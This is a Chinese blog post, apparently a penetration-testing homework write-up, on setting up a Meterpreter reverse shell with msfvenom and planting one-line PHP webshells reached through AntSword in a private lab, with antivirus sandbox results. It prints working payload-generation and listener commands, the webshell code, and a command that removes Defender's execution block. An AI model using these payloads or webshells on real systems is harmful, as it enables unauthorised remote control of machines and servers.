@@ -1,0 +1,521 @@
+
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="utf-8" />
+    <title>Meterpreter 远程控制与一句话木马 | elden_lord的博客</title>
+    <meta name="author" content="Elden Lord" />
+    <meta name="description" content="" />
+    <meta name="keywords" content="" />
+    <meta
+        name="viewport"
+        content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=0"
+    />
+    <link rel="icon" href="/images/avatar.jpg" />
+    <link rel="preconnect" href="https://s4.zstatic.net" />
+<script src="https://s4.zstatic.net/ajax/libs/vue/3.3.7/vue.global.prod.min.js"></script>
+<link rel="stylesheet" href="https://s4.zstatic.net/ajax/libs/font-awesome/6.4.2/css/all.min.css" />
+<link rel="preconnect" href="https://fonts.googleapis.cn" />
+<link rel="preconnect" href="https://fonts.gstatic.cn" crossorigin />
+<link
+    rel="stylesheet"
+    href="https://fonts.googleapis.cn/css2?family=Fira+Code:wght@400;500;600;700&family=Lexend:wght@400;500;600;700;800;900&family=Noto+Sans+SC:wght@400;500;600;700;800;900&display=swap"
+/>
+<script> const mixins = {}; </script>
+
+<script src="https://polyfill.alicdn.com/v3/polyfill.min.js?features=default"></script>
+
+
+<script src="https://s4.zstatic.net/ajax/libs/highlight.js/11.9.0/highlight.min.js"></script>
+<script src="https://s4.zstatic.net/ajax/libs/highlightjs-line-numbers.js/2.8.0/highlightjs-line-numbers.min.js"></script>
+<link
+    rel="stylesheet"
+    href="https://s4.zstatic.net/ajax/libs/highlight.js/11.9.0/styles/github.min.css"
+/>
+<script src="/js/lib/highlight.js"></script>
+
+
+
+<script src="/js/lib/preview.js"></script>
+
+
+
+
+
+
+
+
+
+<link rel="stylesheet" href="/css/main.css" />
+
+<meta name="generator" content="Hexo 8.1.1"></head>
+<body>
+    <div id="layout">
+        <transition name="fade">
+            <div id="loading" v-show="loading">
+                <div id="loading-circle">
+                    <h2>LOADING</h2>
+                    <p>加载过慢请开启缓存 浏览器默认开启</p>
+                    <img src="/images/loading.gif" />
+                </div>
+            </div>
+        </transition>
+        <div id="menu" :class="{ hidden: hiddenMenu, 'menu-color': menuColor}">
+    <nav id="desktop-menu">
+        <a class="title" href="/">
+            <span>ELDEN_LORD的博客</span>
+        </a>
+        
+        <a href="/">
+            <i class="fa-solid fa-house fa-fw"></i>
+            <span>&ensp;Home</span>
+        </a>
+        
+        <a href="/about">
+            <i class="fa-solid fa-id-card fa-fw"></i>
+            <span>&ensp;About</span>
+        </a>
+        
+        <a href="/archives">
+            <i class="fa-solid fa-box-archive fa-fw"></i>
+            <span>&ensp;Archives</span>
+        </a>
+        
+        <a href="/categories">
+            <i class="fa-solid fa-bookmark fa-fw"></i>
+            <span>&ensp;Categories</span>
+        </a>
+        
+        <a href="/tags">
+            <i class="fa-solid fa-tags fa-fw"></i>
+            <span>&ensp;Tags</span>
+        </a>
+        
+    </nav>
+    <nav id="mobile-menu">
+        <div class="title" @click="showMenuItems = !showMenuItems">
+            <i class="fa-solid fa-bars fa-fw"></i>
+            <span>&emsp;ELDEN_LORD的博客</span>
+        </div>
+        <transition name="slide">
+            <div class="items" v-show="showMenuItems">
+                
+                <a href="/">
+                    <div class="item">
+                        <div style="min-width: 20px; max-width: 50px; width: 10%">
+                            <i class="fa-solid fa-house fa-fw"></i>
+                        </div>
+                        <div style="min-width: 100px; max-width: 150%; width: 20%">Home</div>
+                    </div>
+                </a>
+                
+                <a href="/about">
+                    <div class="item">
+                        <div style="min-width: 20px; max-width: 50px; width: 10%">
+                            <i class="fa-solid fa-id-card fa-fw"></i>
+                        </div>
+                        <div style="min-width: 100px; max-width: 150%; width: 20%">About</div>
+                    </div>
+                </a>
+                
+                <a href="/archives">
+                    <div class="item">
+                        <div style="min-width: 20px; max-width: 50px; width: 10%">
+                            <i class="fa-solid fa-box-archive fa-fw"></i>
+                        </div>
+                        <div style="min-width: 100px; max-width: 150%; width: 20%">Archives</div>
+                    </div>
+                </a>
+                
+                <a href="/categories">
+                    <div class="item">
+                        <div style="min-width: 20px; max-width: 50px; width: 10%">
+                            <i class="fa-solid fa-bookmark fa-fw"></i>
+                        </div>
+                        <div style="min-width: 100px; max-width: 150%; width: 20%">Categories</div>
+                    </div>
+                </a>
+                
+                <a href="/tags">
+                    <div class="item">
+                        <div style="min-width: 20px; max-width: 50px; width: 10%">
+                            <i class="fa-solid fa-tags fa-fw"></i>
+                        </div>
+                        <div style="min-width: 100px; max-width: 150%; width: 20%">Tags</div>
+                    </div>
+                </a>
+                
+            </div>
+        </transition>
+    </nav>
+</div>
+<transition name="fade">
+    <div id="menu-curtain" @click="showMenuItems = !showMenuItems" v-show="showMenuItems"></div>
+</transition>
+
+        <div id="main" :class="loading ? 'into-enter-from': 'into-enter-active'">
+            <div class="article">
+    <div>
+        <h1>Meterpreter 远程控制与一句话木马</h1>
+    </div>
+    <div class="info">
+        <span class="date">
+            <span class="icon">
+                <i class="fa-solid fa-calendar fa-fw"></i>
+            </span>
+            2026/11/20
+        </span>
+        
+        <span class="category">
+            <a href="/categories/%E7%BD%91%E7%BB%9C%E5%AE%89%E5%85%A8/">
+                <span class="icon">
+                    <i class="fa-solid fa-bookmark fa-fw"></i>
+                </span>
+                网络安全
+            </a>
+        </span>
+        
+        
+        <span class="tags">
+            <span class="icon">
+                <i class="fa-solid fa-tags fa-fw"></i>
+            </span>
+            
+            
+            <span class="tag">
+                
+                <a href="/tags/%E6%B8%97%E9%80%8F%E6%B5%8B%E8%AF%95/" style="color: #ffa2c4">
+                    渗透测试
+                </a>
+            </span>
+            
+            <span class="tag">
+                
+                <a href="/tags/Meterpreter/" style="color: #ff7d73">
+                    Meterpreter
+                </a>
+            </span>
+            
+            <span class="tag">
+                
+                <a href="/tags/Metasploit/" style="color: #00bcd4">
+                    Metasploit
+                </a>
+            </span>
+            
+            <span class="tag">
+                
+                <a href="/tags/%E4%B8%80%E5%8F%A5%E8%AF%9D%E6%9C%A8%E9%A9%AC/" style="color: #ffa2c4">
+                    一句话木马
+                </a>
+            </span>
+            
+            <span class="tag">
+                
+                <a href="/tags/%E8%9A%81%E5%89%91/" style="color: #00a596">
+                    蚁剑
+                </a>
+            </span>
+            
+        </span>
+        
+    </div>
+    
+    <div class="content" v-pre>
+        <blockquote>
+<p>环境：Kali（192.168.15.128）+ Windows 11 物理机（192.168.15.1），VMware NAT 模式，同网段。</p>
+</blockquote>
+<p>这次作业要复现两件事：用 msfvenom 生成被控端、拿到 Meterpreter 会话并送沙箱检测；再往网站里写一句话木马，用蚁剑连上去控制。</p>
+<h2 id="一、为什么用反向连接"><a href="#一、为什么用反向连接" class="headerlink" title="一、为什么用反向连接"></a>一、为什么用反向连接</h2><p>远程控制分正向和反向。正向是攻击者主动去连被控端，可一旦被控端在 NAT 后面、或者有防火墙挡着，就连不上。</p>
+<p>反向反过来：<strong>被控端主动连攻击者</strong>，攻击机只要有一个能访问的地址和一个监听端口就行。所以实际渗透基本都是用反向连接。</p>
+<p>本实验用的 <code>windows/meterpreter/reverse_tcp</code> 就是这个思路：被控端连上来之后，攻击机再把 Meterpreter 的完整功能模块（stage）传过去。</p>
+<span id="more"></span>
+
+<h2 id="二、生成被控端"><a href="#二、生成被控端" class="headerlink" title="二、生成被控端"></a>二、生成被控端</h2><pre><code class="language-bash">msfvenom -p windows/meterpreter/reverse_tcp LHOST=192.168.15.128 LPORT=5000 -f exe -o payload.exe
+</code></pre>
+<p>输出里两个数字值得注意：<code>Payload size: 355 bytes</code> 是 shellcode 本身，<code>Final size of exe file: 7168 bytes</code> 是加上 PE 头之后的成品。</p>
+<p>没加 <code>-e</code> 编码器，输出的是原始载荷——这也解释了后面为什么本地杀软和云沙箱都能直接认出来。</p>
+<h2 id="三、起监听，等它连回来"><a href="#三、起监听，等它连回来" class="headerlink" title="三、起监听，等它连回来"></a>三、起监听，等它连回来</h2><pre><code class="language-text">msfconsole -q
+use exploit/multi/handler
+set payload windows/meterpreter/reverse_tcp
+set lhost 192.168.15.128
+set lport 5000
+exploit
+</code></pre>
+<p>payload、LHOST、LPORT 三处必须和生成时完全一致，否则被控端连过来对不上，会话建不起来。</p>
+<p>看到 <code>Started reverse TCP handler on 192.168.15.128:5000</code> 之后光标停住，这是正常的，它在等被控端。</p>
+<p>把 <code>payload.exe</code> 拷到被控端双击，没有窗口也没有提示（Meterpreter 是静默运行的）。几秒后 Kali 这边会打印：</p>
+<pre><code class="language-text">[*] Meterpreter session 1 opened (192.168.15.128:5000 -&gt; 192.168.15.1:xxxxx)
+</code></pre>
+<p>箭头是”被控端 → 攻击机”，正是反向连接的体现。</p>
+<h2 id="四、拿到会话能做什么"><a href="#四、拿到会话能做什么" class="headerlink" title="四、拿到会话能做什么"></a>四、拿到会话能做什么</h2><p>先进去确认身份和系统信息：</p>
+<pre><code class="language-text">sysinfo
+getuid
+</code></pre>
+<p>结果：</p>
+<table>
+<thead>
+<tr>
+<th>命令</th>
+<th>返回</th>
+</tr>
+</thead>
+<tbody><tr>
+<td><code>sysinfo</code></td>
+<td><code>LAPTOP-MSTGSDSE</code> &#x2F; Windows 11 24H2+ (Build 26300) &#x2F; x64 &#x2F; <code>Meterpreter: x86/windows</code></td>
+</tr>
+<tr>
+<td><code>getuid</code></td>
+<td><code>LAPTOP-MSTGSDSE\ROG</code></td>
+</tr>
+</tbody></table>
+<p><img src="/images/meterpreter/mt-01-sysinfo.png" alt="sysinfo 与 getuid"></p>
+<p>注意 <code>Architecture: x64</code> 和 <code>Meterpreter: x86/windows</code> 同时出现，说明载荷是 32 位的，在 64 位系统上以 WOW64 方式跑。<code>getuid</code> 返回的是普通用户，说明当前没提权。</p>
+<p>再往下 <code>ps</code> 能看进程列表、<code>screenshot</code> 能截桌面、<code>shell</code> 能进系统命令行——远程控制的基本能力就齐了。</p>
+<h2 id="五、扔进沙箱检测"><a href="#五、扔进沙箱检测" class="headerlink" title="五、扔进沙箱检测"></a>五、扔进沙箱检测</h2><p>把 <code>payload.exe</code> 提交到<a target="_blank" rel="noopener" href="https://s.threatbook.com/">微步云沙箱</a>，环境选 Win10(1903 64bit)。结果：</p>
+<table>
+<thead>
+<tr>
+<th>项目</th>
+<th>结果</th>
+</tr>
+</thead>
+<tbody><tr>
+<td>判定</td>
+<td><strong>恶意</strong></td>
+</tr>
+<tr>
+<td>分类 &#x2F; 家族</td>
+<td>木马 &#x2F; Agent</td>
+</tr>
+<tr>
+<td>引擎检出</td>
+<td><strong>11 &#x2F; 28</strong></td>
+</tr>
+<tr>
+<td>文件类型</td>
+<td>PE32 executable (GUI) Intel 80386, 5 sections</td>
+</tr>
+<tr>
+<td>SHA256</td>
+<td><code>f2757df163f473b4a9f10669478e2af2bc68a18aa694728ee5db73f81f82cfbc</code></td>
+</tr>
+<tr>
+<td>MD5</td>
+<td><code>4ac6a69bd0b934bebcc252fb357cb5ce</code></td>
+</tr>
+</tbody></table>
+<p>几个引擎的报毒名直接把载荷来源写脸上了：</p>
+<table>
+<thead>
+<tr>
+<th>引擎</th>
+<th>检出名</th>
+</tr>
+</thead>
+<tbody><tr>
+<td>微软 MSE</td>
+<td><code>Trojan:Win32/Meterpreter.RPZ!MTB</code></td>
+</tr>
+<tr>
+<td>大蜘蛛 Dr.Web</td>
+<td><code>BackDoor.Meterpreter.1462</code></td>
+</tr>
+<tr>
+<td>Avast</td>
+<td><code>Win32:MsfShell-E</code></td>
+</tr>
+<tr>
+<td>卡巴斯基</td>
+<td><code>HEUR:Trojan.Win32.Agent.gen</code></td>
+</tr>
+</tbody></table>
+<p><img src="/images/meterpreter/mt-02-sandbox.png" alt="微步云沙箱报告"></p>
+<p><code>Meterpreter</code>、<code>MsfShell</code> 这两个词直接对应我生成时用的 <code>windows/meterpreter/reverse_tcp</code>。</p>
+<p>还有一个细节：沙箱里回连 <code>192.168.15.128:5000</code> 是<strong>超时失败</strong>的——那是私网地址，沙箱根本到不了。但它照样判恶意，说明判定靠的是静态特征（网络函数导入、内嵌 IP 端口、PE 结构），不是”能不能连上”。</p>
+<p>顺带一提，本机 Windows Defender 也拦了，报 <code>Trojan:Win32/Zusy.NCD!MTB</code>，还顺手给文件加了一条”拒绝执行”的 ACL，导致双击直接报”Windows 无法访问指定设备、路径或文件”。这个坑下面细说。</p>
+<h2 id="六、一句话木马：为什么得写两个"><a href="#六、一句话木马：为什么得写两个" class="headerlink" title="六、一句话木马：为什么得写两个"></a>六、一句话木马：为什么得写两个</h2><p>课件给的一句话木马是 <code>system</code> 型：</p>
+<pre><code class="language-php">&lt;?php system($_REQUEST[&#39;cmd&#39;]);?&gt;
+</code></pre>
+<p>它的原理很直接：把 URL 里 <code>cmd</code> 参数的值交给系统 shell 执行，结果输出到页面。访问 <code>shell.php?cmd=ifconfig</code> 就能看到命令结果。</p>
+<p>但<strong>蚁剑连不上这种木马</strong>。蚁剑的工作方式是把一段 PHP 代码 POST 过去，靠 <code>eval()</code> 执行；而 <code>system()</code> 是把它交给 shell 处理，PHP 代码到了 <code>/bin/sh</code> 手里只会报语法错误。</p>
+<p>所以要准备两个文件：</p>
+<table>
+<thead>
+<tr>
+<th>文件</th>
+<th>内容</th>
+<th>用途</th>
+</tr>
+</thead>
+<tbody><tr>
+<td><code>shell.php</code></td>
+<td><code>&lt;?php system($_REQUEST[&#39;cmd&#39;]);?&gt;</code></td>
+<td>浏览器 <code>?cmd=</code> 直接验证</td>
+</tr>
+<tr>
+<td><code>ant.php</code></td>
+<td><code>&lt;?php @eval($_POST[&#39;ant&#39;]);?&gt;</code></td>
+<td>给蚁剑连，密码是 <code>ant</code></td>
+</tr>
+</tbody></table>
+<h2 id="七、写进去、连上去"><a href="#七、写进去、连上去" class="headerlink" title="七、写进去、连上去"></a>七、写进去、连上去</h2><p>Kali 自带 Apache，根目录是 <code>/var/www/html</code>：</p>
+<pre><code class="language-bash">sudo systemctl start apache2
+
+sudo tee /var/www/html/shell.php &lt;&lt;&#39;EOF&#39;
+&lt;?php system($_REQUEST[&#39;cmd&#39;]);?&gt;
+EOF
+
+sudo tee /var/www/html/ant.php &lt;&lt;&#39;EOF&#39;
+&lt;?php @eval($_POST[&#39;ant&#39;]);?&gt;
+EOF
+</code></pre>
+<p><code>&lt;&lt;&#39;EOF&#39;</code> 的单引号不能省，否则 <code>$</code> 会被 shell 先展开，写进去的内容就变形了。</p>
+<p><img src="/images/meterpreter/mt-03-webshell.png" alt="启动 Apache 并写入木马"></p>
+<p>写完后浏览器验证两条：</p>
+<table>
+<thead>
+<tr>
+<th>访问</th>
+<th>预期</th>
+</tr>
+</thead>
+<tbody><tr>
+<td><code>http://192.168.15.128/shell.php?cmd=ifconfig</code></td>
+<td>返回网卡信息（命令执行成功）</td>
+</tr>
+<tr>
+<td><code>http://192.168.15.128/ant.php</code></td>
+<td>空白页（正常，说明 PHP 解析了）</td>
+</tr>
+</tbody></table>
+<p>然后在蚁剑里加一条数据：</p>
+<table>
+<thead>
+<tr>
+<th>项</th>
+<th>值</th>
+</tr>
+</thead>
+<tbody><tr>
+<td>URL</td>
+<td><code>http://192.168.15.128/ant.php</code></td>
+</tr>
+<tr>
+<td>密码</td>
+<td><code>ant</code></td>
+</tr>
+<tr>
+<td>类型 &#x2F; 编码</td>
+<td>PHP &#x2F; base64</td>
+</tr>
+</tbody></table>
+<p>连上之后文件管理里能看到 <code>/var/www/html</code> 下的全部文件，包括刚写的 <code>ant.php</code>（30 字节）和 <code>shell.php</code>（34 字节），可以直接浏览、编辑、上传下载。</p>
+<p><img src="/images/meterpreter/mt-04-antsword.png" alt="蚁剑文件管理"></p>
+<p>到这一步 Web 层的控制权就拿到手了，和 Meterpreter 那种”整机控制”比，权限低（<code>www-data</code>）但隐蔽得多。</p>
+<h2 id="八、踩的坑"><a href="#八、踩的坑" class="headerlink" title="八、踩的坑"></a>八、踩的坑</h2><table>
+<thead>
+<tr>
+<th>问题</th>
+<th>原因</th>
+<th>解决</th>
+</tr>
+</thead>
+<tbody><tr>
+<td>双击 payload 报”Windows 无法访问指定设备、路径或文件”</td>
+<td>Defender 处置样本时给文件加了 <code>Everyone:(DENY)(X)</code> 拒绝执行 ACL，路径排除项管不到</td>
+<td>管理员执行 <code>icacls &quot;文件&quot; /remove:d Everyone</code></td>
+</tr>
+<tr>
+<td>蚁剑一直连不上，但浏览器访问木马正常</td>
+<td>连的是 system 型木马</td>
+<td>换成 eval 型 <code>ant.php</code>，密码填 <code>ant</code></td>
+</tr>
+<tr>
+<td><code>msfvenom -o /root/payload.exe</code> 报 Permission denied</td>
+<td>当前用户不是 root</td>
+<td>输出到当前目录</td>
+</tr>
+<tr>
+<td>沙箱里回连一直超时</td>
+<td>LHOST 是私网地址</td>
+<td>正常现象，不影响判定</td>
+</tr>
+</tbody></table>
+<h2 id="九、小结"><a href="#九、小结" class="headerlink" title="九、小结"></a>九、小结</h2><p>两条路本质是一回事：<strong>先在目标上放一个能执行代码的东西，再找一条通道把它用起来</strong>。</p>
+<p>Meterpreter 靠的是一个 exe 加一条 TCP 反向连接，权限跟运行它的用户走，能做截屏、传文件、开 shell；一句话木马靠的是一个 php 文件加一次 HTTP 请求，混在正常 Web 流量里，隐蔽但权限通常只有 <code>www-data</code>。</p>
+<p>最有意思的是沙箱那一环：没做任何免杀的原始载荷，本地 Defender 和云端沙箱都一眼认出，报毒名里直接写着 Meterpreter、MsfShell。这也说明特征码检测对公开载荷有多有效，真实攻防里做免杀不是可选项。</p>
+<h2 id="参考"><a href="#参考" class="headerlink" title="参考"></a>参考</h2><ul>
+<li><a target="_blank" rel="noopener" href="https://docs.metasploit.com/docs/using-metasploit/advanced/meterpreter/">Metasploit 文档 - Meterpreter</a></li>
+<li><a target="_blank" rel="noopener" href="https://s.threatbook.com/">微步在线云沙箱</a></li>
+<li><a target="_blank" rel="noopener" href="https://github.com/AntSwordProject/antSword">中国蚁剑 AntSword</a></li>
+</ul>
+
+    </div>
+    
+    
+    
+    
+    <div id="comment">
+        <div id="giscus-container" class="giscus"></div>
+    </div>
+    
+    
+    
+    
+</div>
+
+            <footer id="footer">
+    <div id="footer-wrap">
+        <div>
+            &copy;
+            2022 - 2026 elden_lord的博客
+            <span id="footer-icon">
+                <i class="fa-solid fa-font-awesome fa-fw"></i>
+            </span>
+            &commat;Elden Lord
+        </div>
+        <div>
+            Based on the <a target="_blank" rel="noopener" href="https://hexo.io">Hexo Engine</a> &amp;
+            <a target="_blank" rel="noopener" href="https://github.com/theme-particlex/hexo-theme-particlex">ParticleX Theme</a>
+        </div>
+        
+    </div>
+</footer>
+
+        </div>
+        
+        <transition name="fade">
+            <div id="preview" ref="preview" v-show="previewShow">
+                <img id="preview-content" ref="previewContent" />
+            </div>
+        </transition>
+        
+    </div>
+    <script src="/js/main.js"></script>
+    
+    
+<script
+    src="https://giscus.app/client.js"
+    data-repo="aoligei11172/aoligei11172.github.io"
+    data-repo-id="R_kgDOR5V77g"
+    data-category="General"
+    data-category-id="DIC_kwDOR5V77s4DKNkA"
+    data-mapping="pathname"
+    data-strict="0"
+    data-reactions-enabled="1"
+    data-emit-metadata="0"
+    data-input-position="bottom"
+    data-theme="preferred_color_scheme"
+    data-lang="zh-CN"
+    crossorigin
+    async
+></script>
+
+
+
+
+
+    
+</body>
+</html>
